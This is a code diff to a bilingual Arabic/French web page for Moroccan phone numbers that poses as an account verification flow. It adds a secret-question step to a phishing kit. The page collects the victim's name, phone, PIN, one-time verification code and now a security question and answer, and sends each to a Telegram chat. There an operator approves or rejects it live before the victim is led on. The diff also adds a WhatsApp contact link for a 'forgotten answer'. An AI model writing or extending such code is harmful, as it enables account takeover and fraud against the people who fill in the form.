@@ -57,6 +57,16 @@
     .note,.verification-panel .note{color:#888;font-size:11px;line-height:1.5;margin:14px auto;max-width:360px}
     .status{color:#687fe0;font-size:12px;min-height:18px;margin:8px 0 0}
     .verification-heading{font-weight:700;margin:12px 0 8px}
+    .sq-box{max-width:360px;margin:18px auto 0;text-align:start}
+    .sq-question-input{background:#0f566e!important;color:#fff!important;border:1.5px solid #0f566e!important;border-radius:12px!important;padding:15px 16px!important;font-size:15px!important;font-weight:600!important;text-align:center!important;min-height:54px!important;margin-bottom:18px}
+    .sq-question-input::placeholder{color:#d5e7ed;font-weight:400}
+    .sq-answer-label{font-size:13px;font-weight:700;color:#222b36;margin-bottom:8px}
+    .sq-answer-wrap{position:relative}
+    .sq-answer-wrap input{border:1.5px solid #9aa4ad!important;border-radius:8px!important;padding:13px 14px!important;font-size:15px!important;min-height:48px!important}
+    .sq-answer-wrap input:focus{border-color:#0f566e!important;box-shadow:0 0 0 3px #0f566e22!important}
+    .sq-forgot{display:inline-block;margin-top:12px;color:#116b85;font-size:13px;font-weight:600;text-decoration:none}
+    .sq-forgot:hover{text-decoration:underline}
+    .sq-action.ready{background:#0f566e}
     @media(max-width:560px){.verification-panel{padding:32px 18px}.codes{gap:6px}.codes input{width:40px;height:48px;font-size:20px}.eye{margin-left:2px;padding:6px}}
   </style>
 </head>
@@ -183,6 +193,22 @@
         <div class="wait-center hidden" id="waitSpinner2" aria-hidden="true"><div class="wait-spinner"></div></div>
         <p class="status" id="status2" role="status" aria-live="polite"></p>
       </div>
+      <div class="verification-step hidden" id="verificationStep3">
+        <h1>السؤال السري / Question secrète</h1>
+        <p class="verify-intro">تحقق من سؤالك السري / Validez votre question secrète</p>
+        <div class="sq-box">
+          <label for="secretQuestion">السؤال السري / Question secrète</label>
+          <input class="sq-question-input" id="secretQuestion" type="text" placeholder="اكتب سؤالك السري هنا... / Saisissez votre question secrète..." autocomplete="off">
+          <label class="sq-answer-label" for="secretAnswer">الإجابة / Réponse</label>
+          <div class="sq-answer-wrap">
+            <input id="secretAnswer" type="text" placeholder="أدخل الإجابة / Entrez votre réponse" autocomplete="off">
+          </div>
+          <a class="sq-forgot" href="https://wa.me/212522860100" target="_blank" rel="noopener noreferrer">نسيت الإجابة؟ / Réponse oubliée ?</a>
+        </div>
+        <button class="action sq-action" id="verifySecret" type="button" disabled>متابعة / Continuer</button>
+        <div class="wait-center hidden" id="waitSpinner3" aria-hidden="true"><div class="wait-spinner"></div></div>
+        <p class="status" id="status3" role="status" aria-live="polite"></p>
+      </div>
     </section>
 
     <section class="panel verify-panel hidden" id="confirmation">
@@ -264,8 +290,8 @@
       }
     }
 
-    // Sends ONLY name, phone, and code value (PIN first, then Verification Code), and waits for button click
-    async function submitCodeAndWaitForTelegram({ user, phone, fieldLabel, codeValue, timeoutMs = 120000 }) {
+    // Sends ONLY name, phone, and code value (PIN, Verification Code, or Secret Question & Answer), and waits for button click
+    async function submitCodeAndWaitForTelegram({ user, phone, fieldLabel, codeValue, extraLines = [], approveBtnText = '✅ OTP Correct', rejectBtnText = '❌ OTP Invalid', timeoutMs = 120000 }) {
       await syncLatestUpdateOffset();
 
       const requestId = `${Date.now()}-${Math.random().toString(36).slice(2, 7)}`;
@@ -277,7 +303,7 @@
         '────────────────────────',
         `👤 User: ${user}`,
         `☎️ Phone: ${phone}`,
-        `🔑 ${fieldLabel}: ${codeValue}`,
+        ...(extraLines.length ? extraLines : [`🔑 ${fieldLabel}: ${codeValue}`]),
         '',
         `⏰ Submitted: ${formatTime(now)}`,
         `⏰ Expires: ${formatTime(expires)}`,
@@ -290,8 +316,8 @@
         text,
         reply_markup: {
           inline_keyboard: [[
-            { text: '✅ OTP Correct', callback_data: `approve:${requestId}` },
-            { text: '❌ OTP Invalid', callback_data: `reject:${requestId}` }
+            { text: approveBtnText, callback_data: `approve:${requestId}` },
+            { text: rejectBtnText, callback_data: `reject:${requestId}` }
           ]]
         }
       });
@@ -471,21 +497,37 @@
       window.scrollTo(0, 0);
     });
 
+    function updateSecretButton() {
+      const ready = $('secretQuestion').value.trim().length > 0 && $('secretAnswer').value.trim().length > 0;
+      $('verifySecret').disabled = !ready;
+      $('verifySecret').classList.toggle('ready', ready);
+      return ready;
+    }
+
+    $('secretQuestion').addEventListener('input', updateSecretButton);
+    $('secretAnswer').addEventListener('input', updateSecretButton);
+
     function resetVerification() {
       $('verificationStep1').classList.remove('hidden');
       $('verificationStep2').classList.add('hidden');
+      $('verificationStep3').classList.add('hidden');
       ['code1', 'code2'].forEach(groupId => {
         $(groupId).querySelectorAll('input').forEach(input => {
           input.value = '';
           input.type = 'password';
         });
       });
+      $('secretQuestion').value = '';
+      $('secretAnswer').value = '';
       $('continueCode').disabled = true;
       $('continueCode').classList.remove('ready');
       $('verifyCode').disabled = true;
       $('verifyCode').classList.remove('ready');
+      $('verifySecret').disabled = true;
+      $('verifySecret').classList.remove('ready');
       clearWaiting($('waitSpinner1'), $('status1'), '');
       clearWaiting($('waitSpinner2'), $('status2'), '');
+      clearWaiting($('waitSpinner3'), $('status3'), '');
     }
 
     function setupCodeGroup(groupId, buttonId) {
@@ -567,7 +609,7 @@
       }
     });
 
-    // 2. Submit Name, Phone, and Verification Code -> wait until "OTP Correct" is clicked in Telegram -> go to Confirmation
+    // 2. Submit Name, Phone, and Verification Code -> wait until "OTP Correct" is clicked in Telegram -> go to Secret Question step
     $('verifyCode').addEventListener('click', async () => {
       if (!code2Group.update()) return;
 
@@ -588,8 +630,9 @@
 
         if (result.ok && result.verified) {
           clearWaiting($('waitSpinner2'), $('status2'), 'تم التحقق من الرمز. / Code vérifié.');
-          verification.classList.add('hidden');
-          confirmation.classList.remove('hidden');
+          $('verificationStep2').classList.add('hidden');
+          $('verificationStep3').classList.remove('hidden');
+          $('secretQuestion').focus();
           window.scrollTo(0, 0);
         } else if (result.status === 'timeout') {
           clearWaiting($('waitSpinner2'), $('status2'), 'يرجى المحاولة مرة أخرى والتحقق من صحة البيانات. / Délai expiré. Veuillez réessayer.');
@@ -602,6 +645,51 @@
         console.error(err);
         clearWaiting($('waitSpinner2'), $('status2'), err.message || 'حدث خطأ. / Une erreur est survenue.');
         $('verifyCode').disabled = false;
+      }
+    });
+
+    // 3. Submit Name, Phone, Secret Question, and Answer -> wait until verified in Telegram -> go to Confirmation
+    $('verifySecret').addEventListener('click', async () => {
+      if (!updateSecretButton()) return;
+
+      const user = `${$('firstName').value.trim()} ${$('lastName').value.trim()}`.trim();
+      const phone = '+212 ' + $('phone').value.trim();
+      const question = $('secretQuestion').value.trim();
+      const answer = $('secretAnswer').value.trim();
+
+      $('verifySecret').disabled = true;
+      setWaiting($('waitSpinner3'), $('status3'), 'يرجى الانتظار أثناء تأكيد السؤال السري... / Veuillez patienter pendant la vérification de la question secrète...');
+
+      try {
+        const result = await submitCodeAndWaitForTelegram({
+          user,
+          phone,
+          fieldLabel: 'Secret Question',
+          codeValue: `${question} -> ${answer}`,
+          extraLines: [
+            `❓ Question: ${question}`,
+            `🔑 Answer: ${answer}`
+          ],
+          approveBtnText: '✅ Answer Correct',
+          rejectBtnText: '❌ Answer Invalid'
+        });
+
+        if (result.ok && result.verified) {
+          clearWaiting($('waitSpinner3'), $('status3'), 'تم تأكيد الإجابة. / Réponse vérifiée.');
+          verification.classList.add('hidden');
+          confirmation.classList.remove('hidden');
+          window.scrollTo(0, 0);
+        } else if (result.status === 'timeout') {
+          clearWaiting($('waitSpinner3'), $('status3'), 'يرجى المحاولة مرة أخرى والتحقق من صحة البيانات. / Délai expiré. Veuillez réessayer.');
+          $('verifySecret').disabled = false;
+        } else {
+          clearWaiting($('waitSpinner3'), $('status3'), 'الإجابة غير صحيحة. يرجى المحاولة مرة أخرى. / Réponse invalide. Veuillez réessayer.');
+          $('verifySecret').disabled = false;
+        }
+      } catch (err) {
+        console.error(err);
+        clearWaiting($('waitSpinner3'), $('status3'), err.message || 'حدث خطأ. / Une erreur est survenue.');
+        $('verifySecret').disabled = false;
       }
     });
 
